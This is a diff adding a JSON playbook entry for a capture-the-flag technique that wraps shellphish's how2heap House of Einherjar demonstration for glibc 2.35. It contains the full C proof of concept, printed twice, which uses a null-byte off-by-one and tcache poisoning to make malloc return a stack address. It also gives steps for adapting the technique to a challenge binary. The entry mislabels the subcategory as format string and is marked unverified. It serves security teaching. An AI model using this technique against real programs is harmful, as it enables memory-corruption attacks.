@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-6ca0ccbf60aa",
+  "technique_id": "TECH-8FF9E5572102AC50",
+  "name": "House of Einherjar — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32. The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc(). It has the additional requirement of a heap leak. After filling the tcache list to bypass the restriction of consolidating with a fake chunk, we target the unsorted bin (instead of the small bin) by creating the fake chunk in the heap. The following restriction for normal bins won't allow us to create chunks bigger than the memory allocated from the system in this arena: https://sourceware.org/git/?p=glibc.git;a=commit;f=malloc/malloc.c;h=b90ddd08f6dd688e651df9ee89ca3a69ff88cd0c",
+  "concept": "This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32. The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc(). It has the additional requirement of a heap leak. After filling the tcache list to bypass the restriction of consolidating with a fake chunk, we target the",
+  "objective": "Understand and adapt the House Of Einherjar — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: House Of Einherjar — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_einherjar.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/house_of_einherjar.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_einherjar.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_einherjar.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:29:57.780083+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32. The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc(). It has the additional requirement of a heap leak. After filling the tcache list to bypass the restriction of consolidating with a fake chunk, we target the unsorted bin (instead of the small bin) by creating the fake chunk in the heap. The following restriction for normal bins won't allow us to create chunks bigger than the memory allocated from the system in this arena: https://sourceware.org/git/?p=glibc.git;a=commit;f=malloc/malloc.c;h=b90ddd08f6dd688e651df9ee89ca3a69ff88cd0c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_einherjar.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <stdint.h>\n#include <malloc.h>\n#include <assert.h>\n\nint main()\n{\n\t/*\n\t * This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32.\n\t * The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc().\n\t * It has the additional requirement of a heap leak.\n\t * \n\t * After filling the tcache list to bypass the restriction of consolidating with a fake chunk,\n\t * we target the unsorted bin (instead of the small bin) by creating the fake chunk in the heap.\n\t * The following restriction for normal bins won't allow us to create chunks bigger than the memory\n\t * allocated from the system in this arena:\n\t *\n\t * https://sourceware.org/git/?p=glibc.git;a=commit;f=malloc/malloc.c;h=b90ddd08f6dd688e651df9ee89ca3a69ff88cd0c */\n\n\tsetbuf(stdin, NULL);\n\tsetbuf(stdout, NULL);\n\n\tprintf(\"Welcome to House of Einherjar 2!\\n\");\n\tprintf(\"Tested on Ubuntu 20.10 64bit (glibc-2.32).\\n\");\n\tprintf(\"This technique can be used when you have an off-by-one into a malloc'ed region with a null byte.\\n\");\n\n\tprintf(\"This file demonstrates the house of einherjar attack by creating a chunk overlapping situation.\\n\");\n\tprintf(\"Next, we use tcache poisoning to hijack control flow.\\n\"\n\t\t   \"Because of https://sourceware.org/git/?p=glibc.git;a=commitdiff;h=a1a486d70ebcc47a686ff5846875eacad0940e41,\"\n\t\t   \"now tcache poisoning requires a heap leak.\\n\");\n\n\t// prepare the target,\n\t// due to https://sourceware.org/git/?p=glibc.git;a=commitdiff;h=a1a486d70ebcc47a686ff5846875eacad0940e41,\n\t// it must be properly aligned.\n\tintptr_t stack_var[0x10];\n\tintptr_t *target = NULL;\n\n\t// choose a properly aligned target address\n\tfor(int i=0; i<0x10; i++) {\n\t\tif(((long)&stack_var[i] & 0xf) == 0) {\n\t\t\ttarget = &stack_var[i];\n\t\t\tbreak;\n\t\t}\n\t}\n\tassert(target != NULL);\n\tprintf(\"\\nThe address we want malloc() to return is %p.\\n\", (char *)target);\n\n\tprintf(\"\\nWe allocate 0x38 bytes for 'a' and use it to create a fake chunk\\n\");\n\tintptr_t *a = malloc(0x38);\n\n\t// create a fake chunk\n\tprintf(\"\\nWe create a fake chunk preferably before the chunk(s) we want to overlap, and we must know its address.\\n\");\n\tprintf(\"We set our fwd and bck pointers to point at the fake_chunk in order to pass the unlink checks\\n\");\n\n\ta[0] = 0;\t// prev_size (Not Used)\n\ta[1] = 0x60; // size\n\ta[2] = (size_t) a; // fwd\n\ta[3] = (size_t) a; // bck\n\n\tprintf(\"Our fake chunk at %p looks like:\\n\", a);\n\tprintf(\"prev_size (not used): %#lx\\n\", a[0]);\n\tprintf(\"size: %#lx\\n\", a[1]);\n\tprintf(\"fwd: %#lx\\n\", a[2]);\n\tprintf(\"bck: %#lx\\n\", a[3]);\n\n\tprintf(\"\\nWe allocate 0x28 bytes for 'b'.\\n\"\n\t\t   \"This chunk will be used to overflow 'b' with a single null byte into the metadata of 'c'\\n\"\n\t\t   \"After this chunk is overlapped, it can be freed and used to launch a tcache poisoning attack.\\n\");\n\tuint8_t *b = (uint8_t *) malloc(0x28);\n\tprintf(\"b: %p\\n\", b);\n\n\tint real_b_size = malloc_usable_size(b);\n\tprintf(\"Since we want to overflow 'b', we need the 'real' size of 'b' after rounding: %#x\\n\", real_b_size);\n\n\t/* In this case it is easier if the chunk size attribute has a least significant byte with\n\t * a value of 0x00. The least significant byte of this will be 0x00, because the size of \n\t * the chunk includes the amount requested plus some amount required for the metadata. */\n\tprintf(\"\\nWe allocate 0xf8 bytes for 'c'.\\n\");\n\tuint8_t *c = (uint8_t *) malloc(0xf8);\n\n\tprintf(\"c: %p\\n\", c);\n\n\tuint64_t* c_size_ptr = (uint64_t*)(c - 8);\n\t// This technique works by overwriting the size metadata of an allocated chunk as well as the prev_inuse bit\n\n\tprintf(\"\\nc.size: %#lx\\n\", *c_size_ptr);\n\tprintf(\"c.size is: (0x100) | prev_inuse = 0x101\\n\");\n\n\tprintf(\"We overflow 'b' with a single null byte into the metadata of 'c'\\n\");\n\t// VULNERABILITY\n\tb[real_b_size] = 0;\n\t// VULNERABILITY\n\tprintf(\"c.size: %#lx\\n\", *c_size_ptr);\n\n\tprintf(\"It is easier if b.size is a multiple of 0x100 so you \"\n\t\t   \"don't change the size of b, only its prev_inuse bit\\n\");\n\n\t// Write a fake prev_size to the end of b\n\tprintf(\"\\nWe write a fake prev_size to the last %lu bytes of 'b' so that \"\n\t\t   \"it will consolidate with our fake chunk\\n\", sizeof(size_t));\n\tsize_t fake_size = (size_t)((c - sizeof(size_t) * 2) - (uint8_t*) a);\n\tprintf(\"Our fake prev_size will be %p - %p = %#lx\\n\", c - sizeof(size_t) * 2, a, fake_size);\n\t*(size_t*) &b[real_b_size-sizeof(size_t)] = fake_size;\n\n\t// Change the fake chunk's size to reflect c's new prev_size\n\tprintf(\"\\nMake sure that our fake chunk's size is equal to c's new prev_size.\\n\");\n\ta[1] = fake_size;\n\n\tprintf(\"Our fake chunk size is now %#lx (b.size + fake_prev_size)\\n\", a[1]);\n\n\t// Now we fill the tcache before we free chunk 'c' to consolidate with our fake chunk\n\tprintf(\"\\nFill tcache.\\n\");\n\tintptr_t *x[7];\n\tfor(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++) {\n\t\tx[i] = malloc(0xf8);\n\t}\n\n\tprintf(\"Fill up tcache list.\\n\");\n\tfor(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++) {\n\t\tfree(x[i]);\n\t}\n\n\tprintf(\"Now we free 'c' and this will consolidate with our fake chunk since 'c' prev_inuse is not set\\n\");\n\tfree(c);\n\tprintf(\"Our fake chunk size is now %#lx (c.size + fake_prev_size)\\n\", a[1]);\n\n\tprintf(\"\\nNow we can call malloc() and it will begin in our fake chunk\\n\");\n\n\tintptr_t *d = malloc(0x158);\n\tprintf(\"Next malloc(0x158) is at %p\\n\", d);\n\n\t// tcache poisoning\n\tprintf(\"After the patch https://sourceware.org/git/?p=glibc.git;a=commit;h=77dc0d8643aa99c92bf671352b0a8adde705896f,\\n\"\n\t\t   \"We have to create and free one more chunk for padding before fd pointer hijacking.\\n\");\n\tuint8_t *pad = malloc(0x28);\n\tfree(pad);\n\n\tprintf(\"\\nNow we free chunk 'b' to launch a tcache poisoning attack\\n\");\n\tfree(b);\n\tprintf(\"Now the tcache list has [ %p -> %p ].\\n\", b, pad);\n\n\tprintf(\"We overwrite b's fwd pointer using chunk 'd'\\n\");\n\t// requires a heap leak because it assumes the address of d is known.\n\t// since house of einherjar also requires a heap leak, we can simply just use it here.\n\td[0x30 / 8] = (long)target ^ ((long)&d[0x30/8] >> 12);\n\n\t// take target out\n\tprintf(\"Now we can cash out the target chunk.\\n\");\n\tmalloc(0x28);\n\tintptr_t *e = malloc(0x28);\n\tprintf(\"\\nThe new chunk is at %p\\n\", e);\n\n\t// sanity check\n\tassert(e == target);\n\tprintf(\"Got control on target/stack!\\n\\n\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32. The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc(). It has the additional requirement of a heap leak. After filling the tcache list to bypass the restriction of consolidating with a fake chunk, we target the unsorted bin (instead of the small bin) by creating the fake chunk in the heap. The following restriction for normal bins won't allow us to create chunks bigger than the memory allocated from the system in this arena: https://sourceware.org/git/?p=glibc.git;a=commit;f=malloc/malloc.c;h=b90ddd08f6dd688e651df9ee89ca3a69ff88cd0c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_einherjar.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <stdint.h>\n#include <malloc.h>\n#include <assert.h>\n\nint main()\n{\n\t/*\n\t * This modification to The House of Enherjar, made by Huascar Tejeda - @htejeda, works with the tcache-option enabled on glibc-2.32.\n\t * The House of Einherjar uses an off-by-one overflow with a null byte to control the pointers returned by malloc().\n\t * It has the additional requirement of a heap leak.\n\t * \n\t * After filling the tcache list to bypass the restriction of consolidating with a fake chunk,\n\t * we target the unsorted bin (instead of the small bin) by creating the fake chunk in the heap.\n\t * The following restriction for normal bins won't allow us to create chunks bigger than the memory\n\t * allocated from the system in this arena:\n\t *\n\t * https://sourceware.org/git/?p=glibc.git;a=commit;f=malloc/malloc.c;h=b90ddd08f6dd688e651df9ee89ca3a69ff88cd0c */\n\n\tsetbuf(stdin, NULL);\n\tsetbuf(stdout, NULL);\n\n\tprintf(\"Welcome to House of Einherjar 2!\\n\");\n\tprintf(\"Tested on Ubuntu 20.10 64bit (glibc-2.32).\\n\");\n\tprintf(\"This technique can be used when you have an off-by-one into a malloc'ed region with a null byte.\\n\");\n\n\tprintf(\"This file demonstrates the house of einherjar attack by creating a chunk overlapping situation.\\n\");\n\tprintf(\"Next, we use tcache poisoning to hijack control flow.\\n\"\n\t\t   \"Because of https://sourceware.org/git/?p=glibc.git;a=commitdiff;h=a1a486d70ebcc47a686ff5846875eacad0940e41,\"\n\t\t   \"now tcache poisoning requires a heap leak.\\n\");\n\n\t// prepare the target,\n\t// due to https://sourceware.org/git/?p=glibc.git;a=commitdiff;h=a1a486d70ebcc47a686ff5846875eacad0940e41,\n\t// it must be properly aligned.\n\tintptr_t stack_var[0x10];\n\tintptr_t *target = NULL;\n\n\t// choose a properly aligned target address\n\tfor(int i=0; i<0x10; i++) {\n\t\tif(((long)&stack_var[i] & 0xf) == 0) {\n\t\t\ttarget = &stack_var[i];\n\t\t\tbreak;\n\t\t}\n\t}\n\tassert(target != NULL);\n\tprintf(\"\\nThe address we want malloc() to return is %p.\\n\", (char *)target);\n\n\tprintf(\"\\nWe allocate 0x38 bytes for 'a' and use it to create a fake chunk\\n\");\n\tintptr_t *a = malloc(0x38);\n\n\t// create a fake chunk\n\tprintf(\"\\nWe create a fake chunk preferably before the chunk(s) we want to overlap, and we must know its address.\\n\");\n\tprintf(\"We set our fwd and bck pointers to point at the fake_chunk in order to pass the unlink checks\\n\");\n\n\ta[0] = 0;\t// prev_size (Not Used)\n\ta[1] = 0x60; // size\n\ta[2] = (size_t) a; // fwd\n\ta[3] = (size_t) a; // bck\n\n\tprintf(\"Our fake chunk at %p looks like:\\n\", a);\n\tprintf(\"prev_size (not used): %#lx\\n\", a[0]);\n\tprintf(\"size: %#lx\\n\", a[1]);\n\tprintf(\"fwd: %#lx\\n\", a[2]);\n\tprintf(\"bck: %#lx\\n\", a[3]);\n\n\tprintf(\"\\nWe allocate 0x28 bytes for 'b'.\\n\"\n\t\t   \"This chunk will be used to overflow 'b' with a single null byte into the metadata of 'c'\\n\"\n\t\t   \"After this chunk is overlapped, it can be freed and used to launch a tcache poisoning attack.\\n\");\n\tuint8_t *b = (uint8_t *) malloc(0x28);\n\tprintf(\"b: %p\\n\", b);\n\n\tint real_b_size = malloc_usable_size(b);\n\tprintf(\"Since we want to overflow 'b', we need the 'real' size of 'b' after rounding: %#x\\n\", real_b_size);\n\n\t/* In this case it is easier if the chunk size attribute has a least significant byte with\n\t * a value of 0x00. The least significant byte of this will be 0x00, because the size of \n\t * the chunk includes the amount requested plus some amount required for the metadata. */\n\tprintf(\"\\nWe allocate 0xf8 bytes for 'c'.\\n\");\n\tuint8_t *c = (uint8_t *) malloc(0xf8);\n\n\tprintf(\"c: %p\\n\", c);\n\n\tuint64_t* c_size_ptr = (uint64_t*)(c - 8);\n\t// This technique works by overwriting the size metadata of an allocated chunk as well as the prev_inuse bit\n\n\tprintf(\"\\nc.size: %#lx\\n\", *c_size_ptr);\n\tprintf(\"c.size is: (0x100) | prev_inuse = 0x101\\n\");\n\n\tprintf(\"We overflow 'b' with a single null byte into the metadata of 'c'\\n\");\n\t// VULNERABILITY\n\tb[real_b_size] = 0;\n\t// VULNERABILITY\n\tprintf(\"c.size: %#lx\\n\", *c_size_ptr);\n\n\tprintf(\"It is easier if b.size is a multiple of 0x100 so you \"\n\t\t   \"don't change the size of b, only its prev_inuse bit\\n\");\n\n\t// Write a fake prev_size to the end of b\n\tprintf(\"\\nWe write a fake prev_size to the last %lu bytes of 'b' so that \"\n\t\t   \"it will consolidate with our fake chunk\\n\", sizeof(size_t));\n\tsize_t fake_size = (size_t)((c - sizeof(size_t) * 2) - (uint8_t*) a);\n\tprintf(\"Our fake prev_size will be %p - %p = %#lx\\n\", c - sizeof(size_t) * 2, a, fake_size);\n\t*(size_t*) &b[real_b_size-sizeof(size_t)] = fake_size;\n\n\t// Change the fake chunk's size to reflect c's new prev_size\n\tprintf(\"\\nMake sure that our fake chunk's size is equal to c's new prev_size.\\n\");\n\ta[1] = fake_size;\n\n\tprintf(\"Our fake chunk size is now %#lx (b.size + fake_prev_size)\\n\", a[1]);\n\n\t// Now we fill the tcache before we free chunk 'c' to consolidate with our fake chunk\n\tprintf(\"\\nFill tcache.\\n\");\n\tintptr_t *x[7];\n\tfor(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++) {\n\t\tx[i] = malloc(0xf8);\n\t}\n\n\tprintf(\"Fill up tcache list.\\n\");\n\tfor(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++) {\n\t\tfree(x[i]);\n\t}\n\n\tprintf(\"Now we free 'c' and this will consolidate with our fake chunk since 'c' prev_inuse is not set\\n\");\n\tfree(c);\n\tprintf(\"Our fake chunk size is now %#lx (c.size + fake_prev_size)\\n\", a[1]);\n\n\tprintf(\"\\nNow we can call malloc() and it will begin in our fake chunk\\n\");\n\n\tintptr_t *d = malloc(0x158);\n\tprintf(\"Next malloc(0x158) is at %p\\n\", d);\n\n\t// tcache poisoning\n\tprintf(\"After the patch https://sourceware.org/git/?p=glibc.git;a=commit;h=77dc0d8643aa99c92bf671352b0a8adde705896f,\\n\"\n\t\t   \"We have to create and free one more chunk for padding before fd pointer hijacking.\\n\");\n\tuint8_t *pad = malloc(0x28);\n\tfree(pad);\n\n\tprintf(\"\\nNow we free chunk 'b' to launch a tcache poisoning attack\\n\");\n\tfree(b);\n\tprintf(\"Now the tcache list has [ %p -> %p ].\\n\", b, pad);\n\n\tprintf(\"We overwrite b's fwd pointer using chunk 'd'\\n\");\n\t// requires a heap leak because it assumes the address of d is known.\n\t// since house of einherjar also requires a heap leak, we can simply just use it here.\n\td[0x30 / 8] = (long)target ^ ((long)&d[0x30/8] >> 12);\n\n\t// take target out\n\tprintf(\"Now we can cash out the target chunk.\\n\");\n\tmalloc(0x28);\n\tintptr_t *e = malloc(0x28);\n\tprintf(\"\\nThe new chunk is at %p\\n\", e);\n\n\t// sanity check\n\tassert(e == target);\n\tprintf(\"Got control on target/stack!\\n\\n\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:29:57.780119+00:00",
+  "updated_at": "2026-11-27T17:38:41.873766+00:00"
+}
